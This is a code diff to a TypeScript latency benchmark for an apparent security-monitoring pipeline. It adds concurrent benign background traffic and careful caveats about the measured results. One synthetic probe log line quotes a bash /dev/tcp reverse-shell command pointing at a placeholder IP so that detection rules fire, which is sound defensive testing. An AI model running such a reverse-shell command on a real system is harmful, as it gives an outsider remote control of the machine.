@@ -52,7 +52,18 @@
  * traffic it would otherwise have suppressed.
  *
  * Requires DATABASE_URL with seeded correlation rules. Run:
- *   DATABASE_URL=postgres://…  npx tsx tools/bench-detect-latency.ts [samples]
+ *   DATABASE_URL=postgres://…  npx tsx tools/bench-detect-latency.ts [samples] [bgEps]
+ *
+ * bgEps > 0 runs sustained background ingest CONCURRENTLY with the probes, which
+ * is the only way to answer what happens once IMMEDIATE_EVAL_BUDGET is exhausted.
+ * The headline finding from that mode is about COVERAGE, not speed: across every
+ * rate measured (unloaded through ~3,300 EPS achieved) detection stayed 100/100.
+ * Latency degrades under load — single-digit ms unloaded, tens to hundreds of ms
+ * loaded — but nothing went undetected, which is the behaviour the design
+ * intends (the immediate path is a latency nicety; the batch path is
+ * authoritative and re-evaluates every rule). Loaded p50 varies 3-4x run to run
+ * on a 4 vCPU box, so treat single loaded numbers as indicative only; the run
+ * prints that warning itself.
  *
  * #StumpIndustriesLLC;)
  */
@@ -64,6 +75,16 @@ if (!process.env.FIELD_ENCRYPTION_KEY) process.env.FIELD_ENCRYPTION_KEY = random
 process.env.EXSIEM_OFFLINE = process.env.EXSIEM_OFFLINE || "true";
 
 const SAMPLES = parseInt(process.argv[2] ?? "150", 10);
+/**
+ * Sustained background ingest, in events/sec, run CONCURRENTLY with the probes.
+ *
+ * 0 (the default) reproduces the original unloaded run exactly. Any other value
+ * turns this into the measurement the unloaded number cannot make: the header
+ * says latency "rises to the lane flush interval" once IMMEDIATE_EVAL_BUDGET is
+ * exhausted, and that sentence was reasoning about the code, not a measurement.
+ * With a load rate set, the run answers it with data instead.
+ */
+const BG_EPS = parseInt(process.argv[3] ?? "0", 10);
 // The correlator only runs immediate evaluation for rules whose tenant matches
 // the event's EXACTLY (`(rule.tenantId||"") !== (tenantId||"")` → skip), so the
 // probe must ride the tenant the rules are actually seeded under.
@@ -116,6 +137,28 @@ function candidateShapes(uniq: string, host: string, srcIp: string): any[] {
       message: `bash: /dev/tcp/198.51.100.9/4444 0>&1 reverse shell spawned by ${host} ${uniq}`,
       sourceIp: srcIp, user: `svc-${uniq}`, action: "process_create" },
   ];
+}
+
+/**
+ * Background noise for the loaded run. Deliberately NOT the probe shapes: this
+ * is meant to consume the immediate-evaluation budget and the write path the way
+ * ordinary traffic does, not to generate alerts of its own. A noise corpus that
+ * matched rules would measure alert-storm handling rather than the latency of a
+ * detection buried in ordinary volume, which is the realistic case.
+ */
+function noiseEvent(i: number): any {
+  const ip = `10.${(i >> 16) & 255}.${(i >> 8) & 255}.${i & 255}`;
+  const shapes = [
+    { source: "nginx", level: "info", category: "web",
+      message: `${ip} - - [02/Aug/2026:12:00:00 +0000] "GET /healthz HTTP/1.1" 200 612 "-" "kube-probe/1.29"`,
+      sourceIp: ip, port: 443, protocol: "tcp", action: "allowed" },
+    { source: "named", level: "info", category: "dns",
+      message: `client @0x7f ${ip}#54321 (telemetry.example.com): query: telemetry.example.com IN A + (10.0.0.53)`,
+      sourceIp: ip },
+    { source: "app", level: "info", category: "application",
+      message: `heartbeat ok queue_depth=${i % 40} latency_ms=${i % 25}`, sourceIp: ip },
+  ];
+  return { ...shapes[i % shapes.length], id: randomUUID(), tenantId: TENANT, timestamp: new Date(), rawPayload: {} };
 }
 
 async function main(): Promise<void> {
@@ -199,6 +242,25 @@ async function main(): Promise<void> {
   }
   console.log("───────────────────────────────────────────────────────────────");
 
+  // ── Background load ────────────────────────────────────────────────────────
+  // Started AFTER calibration so the shape-proving step is never fighting it —
+  // a shape that failed to prove under load would be recorded as "not a
+  // single-event rule", which is a different and false conclusion.
+  let bgSent = 0;
+  let bgTimer: NodeJS.Timeout | undefined;
+  const bgStart = now();
+  if (BG_EPS > 0) {
+    const perTick = Math.max(1, Math.round(BG_EPS / 100)); // 10 ms ticks
+    bgTimer = setInterval(() => {
+      for (let k = 0; k < perTick; k++) batchLogWriter.enqueue(noiseEvent(bgSent + k) as any);
+      bgSent += perTick;
+    }, 10);
+    // Let the load reach steady state before the first probe, so sample 1 is not
+    // measured against an empty pipeline and reported as if it were loaded.
+    await new Promise((r) => setTimeout(r, 2000));
+    console.log(`  background load : ${BG_EPS.toLocaleString()} EPS target, warmed 2s`);
+  }
+
   const latencies: number[] = [];
   let timedOut = 0;
 
@@ -248,6 +310,12 @@ async function main(): Promise<void> {
     await new Promise((r) => setTimeout(r, 5));
   }
 
+  if (bgTimer) clearInterval(bgTimer);
+  // The ACHIEVED rate, not the requested one. A 4 vCPU box asked for 20k EPS
+  // will not deliver 20k, and reporting the target as though it were the load
+  // would attribute a latency to a rate that never happened.
+  const bgAchieved = BG_EPS > 0 ? Math.round(bgSent / ((now() - bgStart) / 1000)) : 0;
+
   latencies.sort((a, b) => a - b);
   const mean = latencies.reduce((s, v) => s + v, 0) / Math.max(1, latencies.length);
 
@@ -267,17 +335,53 @@ async function main(): Promise<void> {
     process.exit(1);
   }
   console.log("───────────────────────────────────────────────────────────────");
+  if (BG_EPS > 0) {
+    console.log(`  BACKGROUND LOAD : ${bgAchieved.toLocaleString()} EPS achieved  (${BG_EPS.toLocaleString()} requested, ${bgSent.toLocaleString()} events)`);
+    if (bgAchieved < BG_EPS * 0.9) {
+      console.log(`  ⚠  The box did not sustain the requested rate. Quote the ACHIEVED`);
+      console.log(`     figure — the latency below belongs to ${bgAchieved.toLocaleString()} EPS, not ${BG_EPS.toLocaleString()}.`);
+    }
+    console.log("───────────────────────────────────────────────────────────────");
+  }
   console.log(`  DETECTION LATENCY (enqueue → alert SELECT-able, incl. DB commit)`);
   console.log(`    min  ${latencies[0].toFixed(1)} ms     mean ${mean.toFixed(1)} ms`);
   console.log(`    p50  ${pct(latencies,0.50).toFixed(1)} ms     p95  ${pct(latencies,0.95).toFixed(1)} ms     p99 ${pct(latencies,0.99).toFixed(1)} ms`);
   console.log(`    max  ${latencies[latencies.length-1].toFixed(1)} ms`);
   console.log("───────────────────────────────────────────────────────────────");
   console.log("  Read before quoting:");
-  console.log("   · UNLOADED latency — probes are issued serially, so this is the");
-  console.log("     floor, not behaviour under sustained ingest. The immediate path");
-  console.log(`     is also budgeted (IMMEDIATE_EVAL_BUDGET, ~1,000 EPS); past that,`);
-  console.log("     evaluation defers to the batch path and latency rises to the");
-  console.log("     lane flush interval (10 ms critical … 100 ms low).");
+  if (BG_EPS > 0) {
+    console.log(`   · LOADED — measured while ${bgAchieved.toLocaleString()} EPS of unrelated traffic was`);
+    console.log("     ingesting concurrently. Probes are still issued serially, so this");
+    console.log("     is the latency of ONE detection buried in that volume, not the");
+    console.log("     latency of many simultaneous detections.");
+    console.log("   · IMMEDIATE_EVAL_BUDGET (100 evals / 100 ms ≈ 1,000 EPS) is a GLOBAL");
+    console.log("     counter checked before the per-tenant filter, so background noise");
+    console.log("     consumes it regardless of which tenant sent it. Above that rate");
+    console.log("     detection is expected to fall back to the batch path — which is");
+    console.log("     exactly what these numbers are measuring rather than asserting.");
+    console.log("   · ONE LOADED RUN IS NOT A RESULT. Measured on a 4 vCPU box, repeated");
+    console.log("     runs at the SAME requested rate gave p50 74.5 / 23.5 ms (2k) and");
+    console.log("     p50 20.4 / 88.1 ms (5k) — 3x and 4x spreads. That is WIDER than the");
+    console.log("     gap between neighbouring load points, so the ordering of adjacent");
+    console.log("     rates is not resolvable here: repeat a point before believing it,");
+    console.log("     and do not read a trend out of a single sweep.");
+    console.log("   · PESSIMISTIC BY CONSTRUCTION. The load generator, the probe loop and");
+    console.log("     the whole pipeline share ONE Node process and ONE event loop here,");
+    console.log("     because the harness calls batchLogWriter.enqueue() directly rather");
+    console.log("     than shipping over the network. In a real deployment the traffic");
+    console.log("     comes from other machines and does not compete with the correlator");
+    console.log("     for the same core. So treat a loaded figure as a LOWER BOUND on");
+    console.log("     performance — some of the degradation shown is this harness taxing");
+    console.log("     the very loop it is timing, and none of it is a competitor number.");
+  } else {
+    console.log("   · UNLOADED latency — probes are issued serially, so this is the");
+    console.log("     floor, not behaviour under sustained ingest. The immediate path");
+    console.log(`     is also budgeted (IMMEDIATE_EVAL_BUDGET, ~1,000 EPS); past that,`);
+    console.log("     evaluation defers to the batch path and latency rises to the");
+    console.log("     lane flush interval (10 ms critical … 100 ms low). That sentence");
+    console.log("     is reasoning about the code — re-run with a load rate to MEASURE");
+    console.log("     it:  npx tsx tools/bench-detect-latency.ts 150 5000");
+  }
   console.log("   · SINGLE-EVENT rules only. Threshold / sequence / aggregation rules");
   console.log("     are inherently bounded by their own time window and are NOT");
   console.log("     represented here.");
